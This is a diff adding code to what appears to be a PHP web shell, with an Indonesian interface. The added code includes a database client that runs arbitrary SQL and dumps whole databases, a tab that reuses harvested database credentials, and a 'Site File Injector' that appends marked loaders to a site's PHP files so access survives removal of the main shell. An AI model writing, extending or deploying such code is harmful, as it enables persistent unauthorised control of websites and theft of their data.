+                    </div>
+                    <div>
+                        <div class="muted" style="margin-bottom:2px;font-size:10px;">Password</div>
+                        <input type="text" name="cdb_pass" value="<?php echo h($cc['pass']); ?>" autocomplete="off" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                    </div>
+                    <div>
+                        <div class="muted" style="margin-bottom:2px;font-size:10px;">Database</div>
+                        <input type="text" name="cdb_db" value="<?php echo h($cc['dbname']); ?>" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                    </div>
+                </div>
+                <input type="hidden" name="cdb_path" value="">
+                <div style="margin-top:8px;display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+                    <button type="submit" name="cred_dbtest" value="1" class="btn btn-yellow">Test Connect</button>
+                    <button type="submit" name="cred_dbopen" value="1" class="btn btn-green">Buka di DB Client</button>
+                </div>
+            </form>
+            <?php endforeach; ?>
+        </div>
+    <?php endif; ?>
+</div>
+<?php endif; ?>
+<?php if ($tab === 'dbcli'): ?>
+<?php
+$dbcli_msg = ''; $dbcli_ok = true;
+$dbcli_avail = array();
+if (class_exists('PDO')) { $pd = @PDO::getAvailableDrivers(); if (is_array($pd)) { if (in_array('mysql', $pd) || class_exists('mysqli')) $dbcli_avail[] = 'mysql'; if (in_array('pgsql', $pd)) $dbcli_avail[] = 'pgsql'; if (in_array('sqlite', $pd)) $dbcli_avail[] = 'sqlite'; } }
+if (!$dbcli_avail) { $dbcli_avail = array('mysql'); }
+$dbcli_act = isset($_POST['dbcli_act']) ? (string)$_POST['dbcli_act'] : '';
+if ($dbcli_act === 'connect') {
+    $cfg = array(
+        'driver' => isset($_POST['dbcli_driver']) ? (string)$_POST['dbcli_driver'] : 'mysql',
+        'host' => isset($_POST['dbcli_host']) ? trim((string)$_POST['dbcli_host']) : 'localhost',
+        'port' => isset($_POST['dbcli_port']) ? (int)$_POST['dbcli_port'] : 0,
+        'user' => isset($_POST['dbcli_user']) ? (string)$_POST['dbcli_user'] : '',
+        'pass' => isset($_POST['dbcli_pass']) ? (string)$_POST['dbcli_pass'] : '',
+        'dbname' => isset($_POST['dbcli_db']) ? trim((string)$_POST['dbcli_db']) : '',
+        'path' => isset($_POST['dbcli_path']) ? trim((string)$_POST['dbcli_path']) : '',
+    );
+    if (!in_array($cfg['driver'], array('mysql', 'pgsql', 'sqlite'), true)) {
+        $dbcli_msg = 'Driver tidak didukung.'; $dbcli_ok = false;
+    } else {
+        $tc = dbcli_connect($cfg);
+        if ($tc['ok']) {
+            $_SESSION['dbcli_cfg'] = $cfg;
+            $dbcli_msg = 'Terhubung ke ' . $cfg['driver'] . ' (' . ($cfg['driver'] === 'sqlite' ? $cfg['path'] : $cfg['dbname']) . ').';
+            $dbcli_ok = true;
+        } else { $dbcli_msg = 'Koneksi gagal: ' . $tc['err']; $dbcli_ok = false; }
+    }
+} elseif ($dbcli_act === 'disconnect') {
+    unset($_SESSION['dbcli_cfg']); $dbcli_msg = 'Koneksi ditutup.'; $dbcli_ok = true;
+    $_POST = array();
+}
+$dbcli_cfg = (isset($_SESSION['dbcli_cfg']) && is_array($_SESSION['dbcli_cfg'])) ? $_SESSION['dbcli_cfg'] : null;
+$dbcli_conn = $dbcli_cfg ? dbcli_connect($dbcli_cfg) : null;
+$dbcli_tables = ($dbcli_conn && $dbcli_conn['ok']) ? dbcli_tables($dbcli_conn) : array('ok' => false, 'list' => array(), 'err' => '');
+$dbcli_tbl = isset($_GET['dbtbl']) ? (string)$_GET['dbtbl'] : (isset($_POST['dbcli_tbl']) ? trim((string)$_POST['dbcli_tbl']) : '');
+$dbcli_page = isset($_GET['dbpage']) ? max(1, (int)$_GET['dbpage']) : (isset($_POST['dbcli_page']) ? max(1, (int)$_POST['dbcli_page']) : 1);
+$dbcli_tbl_ok = ($dbcli_conn && $dbcli_conn['ok'] && $dbcli_tbl !== '' && $dbcli_tables['ok'] && in_array($dbcli_tbl, $dbcli_tables['list'], true));
+$dbcli_cols = $dbcli_tbl_ok ? dbcli_columns($dbcli_conn, $dbcli_tbl) : array('ok' => false, 'cols' => array(), 'pk' => array(), 'err' => '');
+$dbcli_pk = ($dbcli_cols['ok'] && count($dbcli_cols['pk']) === 1) ? (string)$dbcli_cols['pk'][0] : '';
+if ($dbcli_tbl_ok && $dbcli_cols['ok'] && ($dbcli_act === 'row_delete' || $dbcli_act === 'row_save' || $dbcli_act === 'row_insert')) {
+    $d = $dbcli_conn['driver']; $qi = dbcli_qident($d, $dbcli_tbl);
+    $fpost = isset($_POST['f']) && is_array($_POST['f']) ? $_POST['f'] : array();
+    $npost = isset($_POST['nul']) && is_array($_POST['nul']) ? $_POST['nul'] : array();
+    if ($dbcli_act === 'row_delete' || $dbcli_act === 'row_save') {
+        $pkcol = isset($_POST['dbcli_pk_col']) ? (string)$_POST['dbcli_pk_col'] : '';
+        $pkval = isset($_POST['dbcli_pk_val']) ? (string)$_POST['dbcli_pk_val'] : '';
+        $valid_pk = false;
+        foreach ($dbcli_cols['cols'] as $c) { if ($c['name'] === $pkcol && !empty($c['pk'])) { $valid_pk = true; break; } }
+        if ($dbcli_pk === '' || !$valid_pk) {
+            $dbcli_msg = 'Tabel ini tidak punya PK tunggal; edit/hapus baris nonaktif.'; $dbcli_ok = false;
+        } elseif ($dbcli_act === 'row_delete') {
+            $r = wpsx_db_exec($dbcli_conn, 'DELETE FROM ' . $qi . ' WHERE ' . dbcli_qident($d, $pkcol) . '=' . dbcli_quote($dbcli_conn, $pkval));
+            if ($r[0]) { $dbcli_msg = 'Baris dihapus (' . $pkcol . '=' . $pkval . ') dari ' . $dbcli_tbl . '.'; $dbcli_ok = true; }
+            else { $dbcli_msg = 'Gagal hapus baris: ' . $r[1]; $dbcli_ok = false; }
+        } else {
+            $sets = array();
+            foreach ($dbcli_cols['cols'] as $c) {
+                $cn = $c['name'];
+                if ($cn === $pkcol || !array_key_exists($cn, $fpost)) continue;
+                if (isset($npost[$cn])) $sets[] = dbcli_qident($d, $cn) . '=NULL';
+                else $sets[] = dbcli_qident($d, $cn) . '=' . dbcli_quote($dbcli_conn, is_array($fpost[$cn]) ? '' : (string)$fpost[$cn]);
+            }
+            if (!$sets) { $dbcli_msg = 'Tidak ada kolom untuk disimpan.'; $dbcli_ok = false; }
+            else {
+                $r = wpsx_db_exec($dbcli_conn, 'UPDATE ' . $qi . ' SET ' . implode(', ', $sets) . ' WHERE ' . dbcli_qident($d, $pkcol) . '=' . dbcli_quote($dbcli_conn, $pkval));
+                if ($r[0]) { $dbcli_msg = 'Baris diupdate (' . $pkcol . '=' . $pkval . ') di ' . $dbcli_tbl . '.'; $dbcli_ok = true; }
+                else { $dbcli_msg = 'Gagal update baris: ' . $r[1]; $dbcli_ok = false; }
+            }
+        }
+    } else {
+        $cols = array(); $vals = array();
+        foreach ($dbcli_cols['cols'] as $c) {
+            $cn = $c['name'];
+            if (!empty($c['auto']) || !array_key_exists($cn, $fpost)) continue;
+            $cols[] = dbcli_qident($d, $cn);
+            if (isset($npost[$cn])) $vals[] = 'NULL';
+            else $vals[] = dbcli_quote($dbcli_conn, is_array($fpost[$cn]) ? '' : (string)$fpost[$cn]);
+        }
+        if (!$cols) { $dbcli_msg = 'Tidak ada kolom untuk diisi.'; $dbcli_ok = false; }
+        else {
+            $r = wpsx_db_exec($dbcli_conn, 'INSERT INTO ' . $qi . ' (' . implode(', ', $cols) . ') VALUES (' . implode(', ', $vals) . ')');
+            if ($r[0]) {
+                $last = '';
+                if ($dbcli_conn['kind'] === 'mysqli') { $lid = (int)@$dbcli_conn['db']->insert_id; if ($lid > 0) $last = ' (insert_id ' . $lid . ')'; }
+                elseif (isset($dbcli_conn['db']) && $dbcli_conn['db'] instanceof PDO) { try { $lid = (int)$dbcli_conn['db']->lastInsertId(); if ($lid > 0) $last = ' (insert_id ' . $lid . ')'; } catch (Exception $e) {} }
+                $dbcli_msg = 'Baris baru ditambahkan ke ' . $dbcli_tbl . $last . '.'; $dbcli_ok = true;
+            } else { $dbcli_msg = 'Gagal insert baris: ' . $r[1]; $dbcli_ok = false; }
+        }
+    }
+}
+$dbcli_rows = null; $dbcli_total = 0; $dbcli_berr = '';
+if ($dbcli_tbl_ok) {
+    $qi = dbcli_qident($dbcli_conn['driver'], $dbcli_tbl);
+    $cr = wpsx_db_select($dbcli_conn, 'SELECT COUNT(*) AS c FROM ' . $qi);
+    if ($cr['ok'] && !empty($cr['rows'])) { $cv = array_values($cr['rows'][0]); $dbcli_total = (int)$cv[0]; }
+    $rr = wpsx_db_select($dbcli_conn, 'SELECT * FROM ' . $qi . ' LIMIT 100 OFFSET ' . (($dbcli_page - 1) * 100));
+    if ($rr['ok']) $dbcli_rows = $rr['rows']; else $dbcli_berr = $rr['err'];
+}
+$dbcli_edit_val = isset($_GET['dbedit']) ? (string)$_GET['dbedit'] : '';
+$dbcli_edit_row = null; $dbcli_edit_err = '';
+if ($dbcli_tbl_ok && $dbcli_cols['ok'] && $dbcli_pk !== '' && $dbcli_edit_val !== '') {
+    $er = wpsx_db_select($dbcli_conn, 'SELECT * FROM ' . dbcli_qident($dbcli_conn['driver'], $dbcli_tbl) . ' WHERE ' . dbcli_qident($dbcli_conn['driver'], $dbcli_pk) . '=' . dbcli_quote($dbcli_conn, $dbcli_edit_val) . ' LIMIT 1');
+    if ($er['ok']) {
+        if (!empty($er['rows'])) $dbcli_edit_row = $er['rows'][0];
+        else $dbcli_edit_err = 'Baris dengan ' . $dbcli_pk . '=' . $dbcli_edit_val . ' tidak ditemukan.';
+    } else { $dbcli_edit_err = $er['err']; }
+}
+$dbcli_q_sql = isset($_POST['dbcli_sql']) ? (string)$_POST['dbcli_sql'] : '';
+$dbcli_q_rows = null; $dbcli_q_msg = ''; $dbcli_q_ok = true;
+if ($dbcli_conn && $dbcli_conn['ok'] && $dbcli_act === 'query' && trim($dbcli_q_sql) !== '') {
+    $first = strtoupper(preg_replace('/^(\s|--[^\n]*\n|\/\*.*?\*\/)+/s', '', $dbcli_q_sql));
+    if (preg_match('/^(SELECT|SHOW|DESCRIBE|DESC|EXPLAIN|PRAGMA|WITH|VALUES|TABLE)\b/', $first)) {
+        $qr = wpsx_db_select($dbcli_conn, $dbcli_q_sql);
+        if ($qr['ok']) { $dbcli_q_rows = $qr['rows']; $dbcli_q_msg = 'OK (' . count($qr['rows']) . ' baris).'; $dbcli_q_ok = true; }
+        else { $dbcli_q_msg = 'Query error: ' . $qr['err']; $dbcli_q_ok = false; }
+    } else {
+        $qe = wpsx_db_exec($dbcli_conn, $dbcli_q_sql);
+        if ($qe[0]) { $dbcli_q_msg = 'Query OK.'; $dbcli_q_ok = true; } else { $dbcli_q_msg = 'Query error: ' . $qe[1]; $dbcli_q_ok = false; }
+    }
+}
+$dbcli_base = '?tab=dbcli&path=' . urlencode($cwd_real);
+$dbcli_tbl_link = $dbcli_base . '&dbtbl=';
+?>
+<div class="box">
+    <div class="name">Generic DB Client</div>
+    <div class="muted" style="margin-bottom:10px;font-size:11px;">Konek manual ke MySQL / PostgreSQL / SQLite tanpa tergantung <code>wp-config.php</code>. Browse tabel, query, dan dump SQL.</div>
+    <?php if ($dbcli_msg !== ''): ?>
+        <div class="msg" style="color:<?php echo $dbcli_ok ? '#7ee787' : '#ff9da7'; ?>;margin-bottom:10px;"><?php echo h($dbcli_msg); ?></div>
+    <?php endif; ?>
+    <?php if ($dbcli_conn && $dbcli_conn['ok']): ?>
+        <div style="padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;margin-bottom:12px;display:flex;flex-wrap:wrap;gap:8px;align-items:center;">
+            <span class="muted">Terhubung:</span>
+            <b style="color:#7ee787;"><?php echo h($dbcli_conn['driver']); ?></b>
+            <code style="font-size:11px;"><?php echo h($dbcli_cfg['driver'] === 'sqlite' ? $dbcli_cfg['path'] : (($dbcli_cfg['user'] !== '' ? $dbcli_cfg['user'] . '@' : '') . $dbcli_cfg['host'] . ((int)$dbcli_cfg['port'] > 0 ? ':' . (int)$dbcli_cfg['port'] : '') . '/' . $dbcli_cfg['dbname'])); ?></code>
+            <form method="post" style="margin-left:auto;">
+                <input type="hidden" name="dbcli_act" value="disconnect">
+                <input type="submit" class="btn btn-red" value="Disconnect" style="padding:2px 8px;font-size:10px;">
+            </form>
+        </div>
+        <?php if ($dbcli_tables['ok']): ?>
+            <div style="display:flex;flex-wrap:wrap;gap:5px;margin-bottom:10px;max-height:160px;overflow:auto;padding:6px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+                <span class="muted" style="width:100%;font-size:10px;">Klik tabel untuk browse (<?php echo count($dbcli_tables['list']); ?>):</span>
+                <?php foreach ($dbcli_tables['list'] as $tname): ?>
+                    <a class="btn" style="padding:2px 6px;font-size:10px;<?php echo $tname === $dbcli_tbl ? 'background:#1f6feb;border-color:#388bfd;' : ''; ?>" href="<?php echo h($dbcli_tbl_link . urlencode($tname)); ?>"><?php echo h($tname); ?></a>
+                <?php endforeach; ?>
+                <form method="post" style="width:100%;margin-top:4px;">
+                    <input type="hidden" name="action" value="dbcli_dump">
+                    <input type="hidden" name="dbtbl" value="__ALL__">
+                    <input type="submit" class="btn btn-green" value="Dump semua tabel (.sql)" style="padding:2px 8px;font-size:10px;">
+                </form>
+            </div>
+        <?php else: ?>
+            <div class="muted" style="color:#ff9da7;margin-bottom:10px;">Gagal list tabel: <?php echo h($dbcli_tables['err']); ?></div>
+        <?php endif; ?>
+        <?php if ($dbcli_tbl !== '' && $dbcli_berr !== ''): ?>
+            <div class="muted" style="color:#ff9da7;margin-bottom:8px;">Gagal browse <code><?php echo h($dbcli_tbl); ?></code>: <?php echo h($dbcli_berr); ?></div>
+        <?php endif; ?>
+        <?php if ($dbcli_tbl !== '' && $dbcli_rows !== null): ?>
+            <div style="margin-bottom:14px;">
+                <div class="muted" style="margin-bottom:6px;font-size:11px;display:flex;flex-wrap:wrap;gap:8px;align-items:center;">
+                    <span>Tabel <code><?php echo h($dbcli_tbl); ?></code> &middot; total <b style="color:#7ee787;"><?php echo $dbcli_total; ?></b> baris &middot; halaman <?php echo $dbcli_page; ?> (100/hal)<?php if ($dbcli_cols['ok'] && $dbcli_pk === ''): ?> &middot; <span style="color:#e3b341;">tanpa PK tunggal: edit/hapus baris nonaktif</span><?php endif; ?></span>
+                    <form method="post" style="display:inline;">
+                        <input type="hidden" name="action" value="dbcli_dump">
+                        <input type="hidden" name="dbtbl" value="<?php echo h($dbcli_tbl); ?>">
+                        <input type="submit" class="btn btn-green" value="Dump .sql" style="padding:2px 8px;font-size:10px;">
+                    </form>
+                    <form method="post" style="display:inline;">
+                        <input type="hidden" name="action" value="dbcli_csv">
+                        <input type="hidden" name="dbtbl" value="<?php echo h($dbcli_tbl); ?>">
+                        <input type="submit" class="btn btn-green" value="Export CSV" style="padding:2px 8px;font-size:10px;">
+                    </form>
+                </div>
+                <?php if ($dbcli_cols['ok'] && $dbcli_pk !== '' && ($dbcli_edit_row !== null || $dbcli_edit_err !== '')): ?>
+                <div style="margin-bottom:12px;padding:10px;background:#0f1117;border:1px solid #388bfd;border-radius:6px;">
+                    <div class="muted" style="margin-bottom:8px;font-weight:bold;color:#e6edf3;">Edit baris &middot; <code><?php echo h($dbcli_tbl); ?></code> &middot; <?php echo h($dbcli_pk); ?>=<code><?php echo h($dbcli_edit_val); ?></code></div>
+                    <?php if ($dbcli_edit_err !== ''): ?>
+                        <div class="muted" style="color:#ff9da7;margin-bottom:8px;"><?php echo h($dbcli_edit_err); ?></div>
+                    <?php else: ?>
+                        <form method="post">
+                            <input type="hidden" name="dbcli_act" value="row_save">
+                            <input type="hidden" name="dbcli_tbl" value="<?php echo h($dbcli_tbl); ?>">
+                            <input type="hidden" name="dbcli_page" value="<?php echo (int)$dbcli_page; ?>">
+                            <input type="hidden" name="dbcli_pk_col" value="<?php echo h($dbcli_pk); ?>">
+                            <input type="hidden" name="dbcli_pk_val" value="<?php echo h($dbcli_edit_val); ?>">
+                            <div style="overflow:auto;">
+                            <table>
+                                <thead><tr><th>Kolom</th><th>Tipe</th><th>NULL</th><th>Value</th></tr></thead>
+                                <tbody>
+                                <?php foreach ($dbcli_cols['cols'] as $c): $cn = $c['name']; $cur = array_key_exists($cn, $dbcli_edit_row) ? $dbcli_edit_row[$cn] : null; $isNull = ($cur === null); $isPk = ($cn === $dbcli_pk); ?>
+                                    <tr>
+                                        <td><code><?php echo h($cn); ?></code><?php if ($isPk): ?> <span style="color:#e3b341;font-size:10px;">PRI</span><?php endif; ?><?php if (!empty($c['auto'])): ?> <span class="muted" style="font-size:10px;">auto</span><?php endif; ?></td>
+                                        <td class="muted" style="font-size:10px;white-space:nowrap;"><?php echo h((string)$c['type']); ?></td>
+                                        <td style="text-align:center;"><input type="checkbox" name="nul[<?php echo h($cn); ?>]" value="1"<?php echo $isNull ? ' checked' : ''; ?><?php echo $isPk ? ' disabled' : ''; ?>></td>
+                                        <td>
+                                            <?php if ($isPk): ?>
+                                                <input type="text" value="<?php echo h($isNull ? '' : (string)$cur); ?>" disabled style="width:100%;box-sizing:border-box;font-size:11px;opacity:.7;">
+                                            <?php elseif (dbcli_is_textarea($c['type'])): ?>
+                                                <textarea name="f[<?php echo h($cn); ?>]" rows="3" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;"><?php echo h($isNull ? '' : (string)$cur); ?></textarea>
+                                            <?php else: ?>
+                                                <input type="text" name="f[<?php echo h($cn); ?>]" value="<?php echo h($isNull ? '' : (string)$cur); ?>" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                                            <?php endif; ?>
+                                        </td>
+                                    </tr>
+                                <?php endforeach; ?>
+                                </tbody>
+                            </table>
+                            </div>
+                            <div style="margin-top:8px;display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+                                <input type="submit" class="btn btn-green" value="Simpan Perubahan" onclick="return confirm('Update baris ini di <?php echo h(addslashes($dbcli_tbl)); ?>?');">
+                                <a class="btn" href="<?php echo h($dbcli_tbl_link . urlencode($dbcli_tbl) . '&dbpage=' . $dbcli_page); ?>">Batal</a>
+                                <span class="muted" style="font-size:10px;">Centang NULL = kolom diisi NULL (abaikan value). Kolom PRI tidak diubah.</span>
+                            </div>
+                        </form>
+                    <?php endif; ?>
+                </div>
+                <?php endif; ?>
+                <?php if ($dbcli_cols['ok']): ?>
+                <div style="overflow:auto;max-height:420px;">
+                <table>
+                    <thead><tr><th>Aksi</th><?php foreach ($dbcli_cols['cols'] as $c): ?><th><?php echo h($c['name']); ?></th><?php endforeach; ?></tr></thead>
+                    <tbody>
+                    <?php if (empty($dbcli_rows)): ?>
+                        <tr><td colspan="<?php echo count($dbcli_cols['cols']) + 1; ?>" class="muted">Tabel kosong.</td></tr>
+                    <?php else: ?>
+                        <?php foreach ($dbcli_rows as $row): ?>
+                        <tr>
+                            <td class="quick" style="white-space:nowrap;">
+                                <?php if ($dbcli_pk !== '' && array_key_exists($dbcli_pk, $row)): $pkv = (string)$row[$dbcli_pk]; ?>
+                                    <a class="btn" style="padding:2px 6px;font-size:10px;" href="<?php echo h($dbcli_tbl_link . urlencode($dbcli_tbl) . '&dbpage=' . $dbcli_page . '&dbedit=' . urlencode($pkv)); ?>">Edit</a>
+                                    <form method="post" style="display:inline;">
+                                        <input type="hidden" name="dbcli_act" value="row_delete">
+                                        <input type="hidden" name="dbcli_tbl" value="<?php echo h($dbcli_tbl); ?>">
+                                        <input type="hidden" name="dbcli_page" value="<?php echo (int)$dbcli_page; ?>">
+                                        <input type="hidden" name="dbcli_pk_col" value="<?php echo h($dbcli_pk); ?>">
+                                        <input type="hidden" name="dbcli_pk_val" value="<?php echo h($pkv); ?>">
+                                        <input type="submit" class="btn btn-red" style="padding:2px 6px;font-size:10px;" value="Hapus" onclick="return confirm('Hapus baris <?php echo h(addslashes($dbcli_pk)); ?>=<?php echo h(addslashes($pkv)); ?> dari <?php echo h(addslashes($dbcli_tbl)); ?>?');">
+                                    </form>
+                                <?php else: ?>
+                                    <span class="muted">-</span>
+                                <?php endif; ?>
+                            </td>
+                            <?php foreach ($dbcli_cols['cols'] as $c): $v = array_key_exists($c['name'], $row) ? $row[$c['name']] : null; ?>
+                            <td style="font-family:Consolas,monospace;font-size:11px;word-break:break-all;max-width:420px;"><?php echo $v === null ? '<span class="muted">NULL</span>' : h((string)$v); ?></td>
+                            <?php endforeach; ?>
+                        </tr>
+                        <?php endforeach; ?>
+                    <?php endif; ?>
+                    </tbody>
+                </table>
+                </div>
+                <details style="margin-top:8px;padding:8px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+                    <summary style="cursor:pointer;color:#7ee787;font-size:11px;">+ Insert baris baru</summary>
+                    <form method="post" style="margin-top:8px;">
+                        <input type="hidden" name="dbcli_act" value="row_insert">
+                        <input type="hidden" name="dbcli_tbl" value="<?php echo h($dbcli_tbl); ?>">
+                        <input type="hidden" name="dbcli_page" value="<?php echo (int)$dbcli_page; ?>">
+                        <div style="overflow:auto;">
+                        <table>
+                            <thead><tr><th>Kolom</th><th>Tipe</th><th>NULL</th><th>Value</th></tr></thead>
+                            <tbody>
+                            <?php foreach ($dbcli_cols['cols'] as $c): $cn = $c['name']; $isAuto = !empty($c['auto']); ?>
+                                <tr>
+                                    <td><code><?php echo h($cn); ?></code><?php if ($isAuto): ?> <span class="muted" style="font-size:10px;">auto</span><?php endif; ?></td>
+                                    <td class="muted" style="font-size:10px;white-space:nowrap;"><?php echo h((string)$c['type']); ?></td>
+                                    <td style="text-align:center;">
+                                        <?php if ($isAuto): ?><span class="muted">-</span><?php else: ?><input type="checkbox" name="nul[<?php echo h($cn); ?>]" value="1"<?php echo (!empty($c['nullable']) && empty($c['pk'])) ? ' checked' : ''; ?>><?php endif; ?>
+                                    </td>
+                                    <td>
+                                        <?php if ($isAuto): ?>
+                                            <span class="muted" style="font-size:10px;">auto increment</span>
+                                        <?php elseif (dbcli_is_textarea($c['type'])): ?>
+                                            <textarea name="f[<?php echo h($cn); ?>]" rows="2" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;"></textarea>
+                                        <?php else: ?>
+                                            <input type="text" name="f[<?php echo h($cn); ?>]" value="" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                                        <?php endif; ?>
+                                    </td>
+                                </tr>
+                            <?php endforeach; ?>
+                            </tbody>
+                        </table>
+                        </div>
+                        <div style="margin-top:8px;display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+                            <input type="submit" class="btn btn-green" value="Insert Baris" onclick="return confirm('Insert baris baru ke <?php echo h(addslashes($dbcli_tbl)); ?>?');">
+                            <span class="muted" style="font-size:10px;">Centang NULL = kolom diisi NULL (abaikan value). Kolom auto dilewati.</span>
+                        </div>
+                    </form>
+                </details>
+                <?php else: ?>
+                <?php echo wpsx_html_table($dbcli_rows, 100); ?>
+                <?php endif; ?>
+                <div style="margin-top:8px;display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+                    <?php if ($dbcli_page > 1): ?>
+                        <a class="btn" href="<?php echo h($dbcli_tbl_link . urlencode($dbcli_tbl) . '&dbpage=' . ($dbcli_page - 1)); ?>">&larr; Prev</a>
+                    <?php endif; ?>
+                    <?php if (($dbcli_page * 100) < $dbcli_total): ?>
+                        <a class="btn" href="<?php echo h($dbcli_tbl_link . urlencode($dbcli_tbl) . '&dbpage=' . ($dbcli_page + 1)); ?>">Next &rarr;</a>
+                    <?php endif; ?>
+                    <a class="btn" href="<?php echo h($dbcli_base); ?>">Tutup browse</a>
+                </div>
+            </div>
+        <?php endif; ?>
+        <form method="post" style="padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+            <div class="muted" style="margin-bottom:6px;font-size:11px;">SQL Runner<?php if ($dbcli_cfg['driver'] === 'pgsql'): ?> (pgsql; schema public)<?php elseif ($dbcli_cfg['driver'] === 'sqlite'): ?> (sqlite)<?php else: ?> (mysql)<?php endif; ?>:</div>
+            <textarea name="dbcli_sql" rows="4" style="width:100%;box-sizing:border-box;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:8px;border-radius:6px;font-family:Consolas,monospace;font-size:12px;" placeholder="<?php echo $dbcli_cfg['driver'] === 'mysql' ? 'SELECT * FROM users LIMIT 20;' : ($dbcli_cfg['driver'] === 'pgsql' ? 'SELECT * FROM public.users LIMIT 20;' : 'SELECT * FROM sqlite_master LIMIT 20;'); ?>"><?php echo h($dbcli_q_sql); ?></textarea>
+            <div style="margin-top:8px;">
+                <input type="hidden" name="dbcli_act" value="query">
+                <input type="submit" class="btn btn-green" value="Run Query" onclick="return confirm('Jalankan query ini ke database?');">
+            </div>
+        </form>
+        <?php if ($dbcli_q_msg !== ''): ?>
+            <div class="msg" style="color:<?php echo $dbcli_q_ok ? '#7ee787' : '#ff9da7'; ?>;margin-top:8px;"><?php echo h($dbcli_q_msg); ?></div>
+        <?php endif; ?>
+        <?php if ($dbcli_q_rows !== null): ?>
+            <div style="margin-top:10px;">
+                <div class="muted" style="margin-bottom:6px;font-size:11px;">Hasil query (<?php echo count($dbcli_q_rows); ?> baris):</div>
+                <?php echo wpsx_html_table($dbcli_q_rows, 200); ?>
+            </div>
+        <?php endif; ?>
+    <?php else: ?>
+        <?php if ($dbcli_cfg && $dbcli_conn && !$dbcli_conn['ok']): ?>
+            <div class="msg" style="color:#ff9da7;margin-bottom:10px;">Koneksi tersimpan gagal dibuka ulang: <?php echo h($dbcli_conn['err']); ?></div>
+        <?php endif; ?>
+        <form method="post" style="padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+            <input type="hidden" name="dbcli_act" value="connect">
+            <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:8px;">
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">Driver</div>
+                    <select name="dbcli_driver" style="width:100%;font-size:11px;">
+                        <?php foreach (array('mysql','pgsql','sqlite') as $dopt): ?><option value="<?php echo h($dopt); ?>"<?php echo in_array($dopt, $dbcli_avail, true) ? '' : ' disabled'; ?>><?php echo h($dopt); ?><?php echo in_array($dopt, $dbcli_avail, true) ? '' : ' (driver tidak tersedia)'; ?></option><?php endforeach; ?>
+                    </select>
+                </div>
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">Host</div>
+                    <input type="text" name="dbcli_host" value="localhost" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">Port (kosong = default)</div>
+                    <input type="text" name="dbcli_port" value="" placeholder="3306 / 5432" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">User</div>
+                    <input type="text" name="dbcli_user" value="" autocomplete="off" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">Password</div>
+                    <input type="password" name="dbcli_pass" value="" autocomplete="new-password" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+                <div>
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">Database</div>
+                    <input type="text" name="dbcli_db" value="" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+                <div style="grid-column:1/-1;">
+                    <div class="muted" style="margin-bottom:3px;font-size:10px;">SQLite file path (khusus driver sqlite)</div>
+                    <input type="text" name="dbcli_path" value="" placeholder="/var/www/app/database.sqlite" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                </div>
+            </div>
+            <div style="margin-top:10px;">
+                <input type="submit" class="btn btn-green" value="Connect">
+                <span class="muted" style="font-size:10px;margin-left:6px;">Kredensial disimpan di session PHP (server-side), bukan di URL.</span>
+            </div>
+        </form>
+    <?php endif; ?>
 </div>
 <?php endif; ?>
 <?php if ($tab === 'mail'): ?>
@@ -2944,6 +5464,103 @@ $lg_defpat = implode(', ', array_merge(array_values(array_unique($lg_ips)), arra
 
     <div class="mf-foot">
         <input type="submit" name="mail_action" value="Kirim" class="btn btn-green">
+    </div>
+</form>
+<?php endif; ?>
+<?php if ($tab === 'inject'): ?>
+<?php
+$ij = rct_state_load($rct_inj_manifest);
+$ij_key = isset($ij['key']) ? $ij['key'] : '';
+$ij_map = isset($ij['files']) && is_array($ij['files']) ? $ij['files'] : array();
+$ij_files = rct_inj_scan($rct_inj_root);
+$ij_inj = 0; $ij_w = 0;
+foreach ($ij_files as $ij_f) {
+    if (@is_writable($ij_f)) $ij_w++;
+    $ij_src = @file_get_contents($ij_f);
+    if ($ij_src !== false && strpos($ij_src, '/*RCT-INJ:START*/') !== false) $ij_inj++;
+}
+$ij_show = array_slice($ij_files, 0, 400);
+$ij_cnt = count($ij_files);
+$ij_url = 'http://' . (isset($_SERVER['HTTP_HOST']) ? $_SERVER['HTTP_HOST'] : 'domain') . '/index.php';
+?>
+<div class="box">
+    <div class="name">Site File Injector</div>
+    <div class="muted" style="font-size:11px;margin:4px 0 12px 0;">
+        nyisipin loader ber-marker ke ujung file PHP situs. shell utama hilang, loader tetap jalan di file aplikasi.
+        docroot: <code><?php echo h($rct_inj_root); ?></code>
+    </div>
+
+    <div style="display:flex; gap:10px; flex-wrap:wrap; margin-bottom:14px;">
+        <div class="mail-form" style="flex:1;min-width:150px;padding:10px;margin:0;background:#0f1117;">
+            <div class="muted" style="font-size:10px;text-transform:uppercase;">file php</div>
+            <div style="font-size:18px;color:#e6edf3;"><?php echo $ij_cnt; ?></div>
+        </div>
